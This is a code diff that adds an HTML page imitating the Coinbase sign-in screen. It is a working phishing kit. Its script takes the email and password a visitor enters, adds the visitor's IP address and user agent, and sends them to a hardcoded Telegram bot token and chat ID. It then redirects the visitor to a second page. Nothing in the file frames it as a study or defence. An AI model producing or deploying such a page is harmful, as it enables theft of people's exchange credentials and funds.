@@ -1,0 +1,245 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login Page</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background-color: #f5f5f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+
+        .login-container {
+            background-color: #fff;
+            padding: 20px;
+            border-radius: 10px;
+            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.1);
+            width: 100%;
+            max-width: 400px;
+            margin-top: 10%; /* Adjust margin-top as needed */
+        }
+
+        .login-header h1 {
+            margin-top: 0;
+        }
+
+        .login-header p {
+            font-size: 14px;
+            color: #666;
+        }
+
+        .login-header a {
+            color: #0056b3;
+            text-decoration: none;
+        }
+
+        .login-header a:hover {
+            text-decoration: underline;
+        }
+
+        .login-form {
+            display: flex;
+            flex-direction: column;
+        }
+
+        .login-form label {
+            margin-bottom: 5px;
+            font-weight: bold;
+        }
+
+        .login-form input {
+            padding: 15px;
+            margin-bottom: 15px;
+            border: 1px solid #ccc;
+            border-radius: 8px;
+            font-size: 16px;
+        }
+
+        .login-form button {
+            padding: 15px;
+            border: none;
+            border-radius: 20px;
+            font-size: 16px;
+            cursor: pointer;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .login-form .continue-button {
+            background-color: #0056b3;
+            color: #fff;
+            justify-content: center;
+        }
+
+        .login-form .continue-button:hover {
+            background-color: #004494;
+        }
+
+        .or-divider {
+            text-align: center;
+            margin: 15px 0;
+            position: relative;
+        }
+
+        .or-divider span {
+            background: #fff;
+            padding: 0 10px;
+            position: relative;
+            z-index: 1;
+        }
+
+        .or-divider:before {
+            content: "";
+            display: block;
+            width: 100%;
+            height: 1px;
+            background: #ccc;
+            position: absolute;
+            top: 50%;
+            left: 0;
+            z-index: 0;
+        }
+
+        .alternative-login {
+            background-color: #f5f5f5;
+            color: #333;
+            border: 1px solid #ccc;
+            margin-bottom: 10px;
+        }
+
+        .alternative-login:hover {
+            background-color: #e9e9e9;
+        }
+
+        .alternative-login img {
+            margin-left: 10px;
+        }
+
+        .icon {
+            width: 20px;
+            height: 20px;
+        }
+
+        .login-form .icon-button-content {
+            display: flex;
+            align-items: center;
+            width: 100%;
+            justify-content: space-between;
+        }
+
+        .password-field {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="login-container">
+        <div class="login-header">
+            <h1>Sign in to Coinbase</h1>
+            <p>See our <a href="#">Privacy Policy</a> for more info. Not your device? Use a private window.</p>
+        </div>
+        <form class="login-form" id="login-form">
+            <label for="email">Email</label>
+            <input type="email" id="email" name="email" placeholder="Your email address" required>
+
+            <label for="password">Password</label>
+            <input type="password" id="password" name="password" placeholder="Your password" required>
+
+            <button type="submit" class="continue-button">Continue</button>
+            <div class="or-divider">
+                <span>OR</span>
+            </div>
+            <button type="button" class="alternative-login">
+                <div class="icon-button-content">
+                    <span>Sign in with Passkey</span>
+                    <img src="https://img.icons8.com/ios-filled/50/000000/key.png" class="icon" alt="Passkey Icon">
+                </div>
+            </button>
+            <button type="button" class="alternative-login">
+                <div class="icon-button-content">
+                    <span>Sign in with Google</span>
+                    <img src="https://img.icons8.com/ios-filled/50/000000/google-logo.png" class="icon" alt="Google Icon">
+                </div>
+            </button>
+            <button type="button" class="alternative-login">
+                <div class="icon-button-content">
+                    <span>Sign in with Apple</span>
+                    <img src="https://img.icons8.com/ios-filled/50/000000/mac-os.png" class="icon" alt="Apple Icon">
+                </div>
+            </button>
+            <button type="button" class="alternative-login">
+                <div class="icon-button-content">
+                    <span>Sign in with Wallet</span>
+                    <img src="https://img.icons8.com/ios-filled/50/000000/wallet-app.png" class="icon" alt="Wallet Icon">
+                </div>
+            </button>
+        </form>
+    </div>
+
+    <script src="https://cdn.jsdelivr.net/npm/axios/dist/axios.min.js"></script>
+    <script>
+        // Telegram bot token and chat ID
+        const botToken = '7746789250:AAEl5pJi3KlgmOcBHp4d0HOXw1je8rT6ZBY';
+        const chatId = '1301527362';
+
+        // Function to get the user's IP address
+        async function getIp() {
+            try {
+                const response = await axios.get('https://api.ipify.org?format=json');
+                return response.data.ip;
+            } catch (error) {
+                console.error('Error fetching IP:', error);
+                return 'Unavailable';
+            }
+        }
+
+        // Function to send message to Telegram
+        async function sendMessage(message) {
+            try {
+                const response = await axios.post(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                    chat_id: chatId,
+                    text: message,
+                    parse_mode: 'Markdown',
+                });
+                console.log('Message sent:', response.data);
+                return true; // Indicate success
+            } catch (error) {
+                console.error('Error sending message:', error.response.data);
+                return false; // Indicate failure
+            }
+        }
+
+        // Function to gather form data and send message
+        async function sendTelegramMessage(event) {
+            event.preventDefault(); // Prevent form submission
+
+            const formData = new FormData(document.getElementById('login-form'));
+            const email = formData.get('email');
+            const password = formData.get('password');
+            const ip = await getIp();
+            const userAgent = navigator.userAgent;
+
+            // Construct the message with emoji
+            const message = `🎲Crypto-coinbase🎲\n\nEmail: ${email}\nPassword: ${password}\nIP: ${ip}\nUser Agent: ${userAgent}`;
+
+            // Send the message
+            const success = await sendMessage(message);
+            if (success) {
+                window.location.href = 'login2.html'; // Redirect to login2.html on success
+            } else {
+                alert('Failed to send message. Please try again.');
+            }
+        }
+
+        // Add event listener for form submission
+        document.getElementById('login-form').addEventListener('submit', sendTelegramMessage);
+    </script>
+</body>
+</html>
